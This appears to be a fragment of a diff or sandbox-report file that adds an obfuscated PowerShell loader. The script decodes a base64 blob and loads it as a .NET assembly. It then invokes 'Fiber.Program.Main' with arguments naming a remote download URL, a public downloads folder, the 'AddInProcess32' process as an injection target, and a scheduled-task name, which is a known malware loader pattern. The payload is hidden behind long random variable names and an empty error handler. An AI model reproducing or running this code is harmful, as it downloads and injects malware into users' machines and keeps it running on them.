huxFpCRT4iBqfNix3hs073w7vM5Kr3Tcin9D01kJlubZpqygm6dau3RuJSLchETk5DYlpnz4rlXBxq6FxkbXN6EW9X72QmUmf1LC3xTlZmzskXEmudydeC2bEQdOFsHnPHTL9Lk0wXMQhLxKsWrs0NALqkR5iuYh0aJRwWDXsFXxMtzEjffoQDGXHKyszhbgFmHkSlEwE -join '';\r\n\
+                \r\n\
+                \r\n\
+                \r\n\
+                [byte[]]$D1RUCP2tUMuf00vjg913iUwsdrcvGUE49siqoeTTQ6PDmRMIqcbNl6ZP6xlTsGQH0IJTrq72ZXnTiop5O1Y0sgpv9sQSeP15cBrYar4GqSpUP13zmDhfjgLfN1cIZcDvqXopRHyH9c8f6TUZiNtJKcXPG52bFPIhCs3ZijaEq60QjSkIRmPusiZpkSMDZ7BraXmKTbl3VVWMfpbafOVBoCy1u2CRMdv7crP0Mfxhz3COPJOQIpcwgvmkltjSacrunnHQoBNrB3R6havWnskNasEMJWhBuVGsoqU2Q77dEjtfm1sqIblvNeTJri32XSEHBnWsfKgJfboOEQ317anDJAdYZNZeU6QFu0sNOBCCKsqz98HOhxTc4BwPfzwhvqDc6eOhn9cOvLRRU7bJAWjtLh6HEplqrTRxuUvjE1t7J4xg0PtZtLYDhiasRT4TVEzdfvQRrkS5xmpjqC0OjUbkKlT3kfXdwb3Ce1gnvyvJS7MjzyXLh6gCEYIoIUxRWKjc91p7Gpuqt1zsiMahRwJkurMWh8Bz24B6c1VBiVkzTTIWMo4z2MrX84koEXh9=[Convert]::FromBase64String($YdblIaNYhlH955Dnhex6CuGIFaBrh1h4Yk4YU9XLN9CRfPdg8TnO2NufT7de2KdjcwQ59drVJv4oS72tSgay2MpTISbJnOLfKAwZTFS4X0Pxm2Umqn4CPIjItc53dKwIH3PJvWD6V4zg1ai357h6cYxXeGPlxHpMAzI5LIy5suVWB7UjrEfaMPEtXq9QIUlJSgYNfg9PPNAe5EKhBczDBcbC8gSjLSa8vdGdUnGj8tKMxT1rrF21xWWbFytp7z6Ir2J62BAFmYwf7nVKdymNYoCBvidm7KYxRhR04khwgq2u3Vnrwx3LUnthO0zsL8de4bLT6jrl9X3Hpp3NSpjzxPcAiQmQdeaKSnb0FCpl8Frx5wN6z5rsjiJnZPTu3LV3o90Nl2dyR6VjjlIn6XNiJ1NJEmuz67dgjhBXW4EbIkF7chntTDgzBGSveVuTVNWKWRWioxwmIiz2LrsK0GIoKyrfyLYnzbtLz2FAqnCadf3S4QJzVxs3zRafYPfqKZT0WQOayLoTMIFxL6UOm5i7Y2uN0OWBzQJXVa3QcFw);\r\n\
+                \r\n\
+                \r\n\
+                \r\n\
+                $ERXFokLGj07nYLRK1IaGHBLIXNRjOzjAfnPyv5y3OmII6fCuOLhXEgyajwSiwOtBHbGxX18HxJCbsjbWriYBG4S3yyJHNGKNpZkoRrSySAcUbJfGTNeMFgcH2ZsIlZ0zYWT3SYnhj3pvJwZmZW1Jhx3l2lt7bPZiSUKUtIW79hHSND4nU9KIWCPQ1bYZDabUWAlIpooJxl8I7po0W9uO9XTJ4jXwiYnBnGn7cjF6WA7tSDotPbpS3Fg2EXkTIumkOXfdDGMLzuJewAG4J9XN4MioJJSqh9740busnfCn17MtAjktFDL01T5DypdZ1gKNvTV0Cc4Se1Stml8ezCvp5yDH0i3lRMyiD6xDddGRkOstj02L6I9ptSDP3qVZT6ognnDze44Fx6EekNJpU7HO18EvnT05c5c9Equvki7xsfKNcaAVWTNoX62rmoOyGbq0Zed11poswBO8RuhsHFxdauDe5ppgW1AyW2fPwQ1mDqAiULTHV0Y9iVYI3LsdK2BJcIrLxvb3O9WLQkPgiG64IV2bL9vgB=[AppDomain]::CurrentDomain.Load($D1RUCP2tUMuf00vjg913iUwsdrcvGUE49siqoeTTQ6PDmRMIqcbNl6ZP6xlTsGQH0IJTrq72ZXnTiop5O1Y0sgpv9sQSeP15cBrYar4GqSpUP13zmDhfjgLfN1cIZcDvqXopRHyH9c8f6TUZiNtJKcXPG52bFPIhCs3ZijaEq60QjSkIRmPusiZpkSMDZ7BraXmKTbl3VVWMfpbafOVBoCy1u2CRMdv7crP0Mfxhz3COPJOQIpcwgvmkltjSacrunnHQoBNrB3R6havWnskNasEMJWhBuVGsoqU2Q77dEjtfm1sqIblvNeTJri32XSEHBnWsfKgJfboOEQ317anDJAdYZNZeU6QFu0sNOBCCKsqz98HOhxTc4BwPfzwhvqDc6eOhn9cOvLRRU7bJAWjtLh6HEplqrTRxuUvjE1t7J4xg0PtZtLYDhiasRT4TVEzdfvQRrkS5xmpjqC0OjUbkKlT3kfXdwb3Ce1gnvyvJS7MjzyXLh6gCEYIoIUxRWKjc91p7Gpuqt1zsiMahRwJkurMWh8Bz24B6c1VBiVkzTTIWMo4z2MrX84koEXh9);\r\n\
+                \r\n\
+                \r\n\
+                \r\n\
+                $j2IvSwVmxBf0ojloX11tbPhTooDhHUWCsJR9O4SbUj0vWkoEBMJoIpdv68cPgQe61OaHlduwqGLkQ5mobYgPMtd2pIAkT1B6QLDQB0tztpNvU3PCxh711SKGcYGNSDjCCdES5r3nahyMvYguXbWEO3a5m3zsaIpZbj2F6RAZOF7rBkNcrHHQmX2mchgPb3mKqUpPElLjMPvgK4MpOeVgDfSdGtZQWwHTwVsj1wGgYdUEOB=@('https://winston1.rf.gd/img_084145.png','','C:\\Users\\Public\\Downloads\\','Name_File','AddInProcess32','','AddInProcess32','','URL','C:\\Users\\Public\\Downloads\\','Name_File','js','1','','Task_Name','0','','','');\r\n\
+                \r\n\
+                \r\n\
+                \r\n\
+                try{\r\n\
+                \r\n\
+                \r\n\
+                \r\n\
+                $27xZlUJoxsUCo1wAHxiD25MloZZD72usXHnOA51r6w4EWABnpNz6kg3YCFLsDSXBi0QqLL3fvAg2liPKuk4ldH12yra19XOZvBlKnGsE36J9SPqwSpbMGhjj2KZspFQeSKnP4rjuUxtyt14J2SmNvvmzXwxzHrczX35fUK6SzwNjkFdW4iUwspefib9j3zEquhcP4ye67DkkxHyXi1L0vx8dtVzZfJVQLD8zGSrTJmgywxI6HqgcM2MSJpQo7l6a00CDH7Nzv5l8C2lWA7T3bYgAWmqLvSWVpuiiHs8YaJoanSr0CEkulAAI9zLrdinv6Em51HZnriZi3VmrdXaqr3a5eOvlihFE1ZqD2AddgkhWBj50YRM2KqlFbVRGkMrkeBA7DfYLZTP1d52h06n7t2kVvxznoHxeUMrLhT9G5CADckvcTmh0XljEfJGauR0ul=$ERXFokLGj07nYLRK1IaGHBLIXNRjOzjAfnPyv5y3OmII6fCuOLhXEgyajwSiwOtBHbGxX18HxJCbsjbWriYBG4S3yyJHNGKNpZkoRrSySAcUbJfGTNeMFgcH2ZsIlZ0zYWT3SYnhj3pvJwZmZW1Jhx3l2lt7bPZiSUKUtIW79hHSND4nU9KIWCPQ1bYZDabUWAlIpooJxl8I7po0W9uO9XTJ4jXwiYnBnGn7cjF6WA7tSDotPbpS3Fg2EXkTIumkOXfdDGMLzuJewAG4J9XN4MioJJSqh9740busnfCn17MtAjktFDL01T5DypdZ1gKNvTV0Cc4Se1Stml8ezCvp5yDH0i3lRMyiD6xDddGRkOstj02L6I9ptSDP3qVZT6ognnDze44Fx6EekNJpU7HO18EvnT05c5c9Equvki7xsfKNcaAVWTNoX62rmoOyGbq0Zed11poswBO8RuhsHFxdauDe5ppgW1AyW2fPwQ1mDqAiULTHV0Y9iVYI3LsdK2BJcIrLxvb3O9WLQkPgiG64IV2bL9vgB.GetType('Fiber.Program');\r\n\
+                \r\n\
+                \r\n\
+                \r\n\
+                $iql5bCcfVwXRuJnXVa9vHrTInogA2JV3dHrXqfPkAlg54hcOvI84qzy82teYke5v7xHbIiNupWhMEbtgtV4UXGadwt6qnq1fBMBzBVTh2xWgJB6qQP3BqaT8i3Kq1gS0MWq0FjhIdrBSpiojPwXn0i98N7W6LCfSRKDb36dVWFDiZYOyy6UjIePMookKFzPepphUFxULu6IZTemprSxFdJPBcJcMnA9hPobxHYJlbdGXkVrhwM4hafoIawBwMudg0duEOkWNQXUs7mbeYc1CKayPR6xD5BFT1ggREtgMWLWI6U4QIz9rbm4UefAIn0db4UZ3cN5LblNlcy1VeRolTQyaZLAcicW2z=$27xZlUJoxsUCo1wAHxiD25MloZZD72usXHnOA51r6w4EWABnpNz6kg3YCFLsDSXBi0QqLL3fvAg2liPKuk4ldH12yra19XOZvBlKnGsE36J9SPqwSpbMGhjj2KZspFQeSKnP4rjuUxtyt14J2SmNvvmzXwxzHrczX35fUK6SzwNjkFdW4iUwspefib9j3zEquhcP4ye67DkkxHyXi1L0vx8dtVzZfJVQLD8zGSrTJmgywxI6HqgcM2MSJpQo7l6a00CDH7Nzv5l8C2lWA7T3bYgAWmqLvSWVpuiiHs8YaJoanSr0CEkulAAI9zLrdinv6Em51HZnriZi3VmrdXaqr3a5eOvlihFE1ZqD2AddgkhWBj50YRM2KqlFbVRGkMrkeBA7DfYLZTP1d52h06n7t2kVvxznoHxeUMrLhT9G5CADckvcTmh0XljEfJGauR0ul.GetMethod('Main');\r\n\
+                \r\n\
+                \r\n\
+                \r\n\
+                $iql5bCcfVwXRuJnXVa9vHrTInogA2JV3dHrXqfPkAlg54hcOvI84qzy82teYke5v7xHbIiNupWhMEbtgtV4UXGadwt6qnq1fBMBzBVTh2xWgJB6qQP3BqaT8i3Kq1gS0MWq0FjhIdrBSpiojPwXn0i98N7W6LCfSRKDb36dVWFDiZYOyy6UjIePMookKFzPepphUFxULu6IZTemprSxFdJPBcJcMnA9hPobxHYJlbdGXkVrhwM4hafoIawBwMudg0duEOkWNQXUs7mbeYc1CKayPR6xD5BFT1ggREtgMWLWI6U4QIz9rbm4UefAIn0db4UZ3cN5LblNlcy1VeRolTQyaZLAcicW2z.Invoke($NULl,[object[]]$j2IvSwVmxBf0ojloX11tbPhTooDhHUWCsJR9O4SbUj0vWkoEBMJoIpdv68cPgQe61OaHlduwqGLkQ5mobYgPMtd2pIAkT1B6QLDQB0tztpNvU3PCxh711SKGcYGNSDjCCdES5r3nahyMvYguXbWEO3a5m3zsaIpZbj2F6RAZOF7rBkNcrHHQmX2mchgPb3mKqUpPElLjMPvgK4MpOeVgDfSdGtZQWwHTwVsj1wGgYdUEOB)}\r\n\
+                \r\n\
+                catch{\r\n\
+                \r\n\
+                \r\n\
+                \r\n\
+                }\r\n\
+                \r\n"
+            - "@Name": User
+              "#text": ref.user
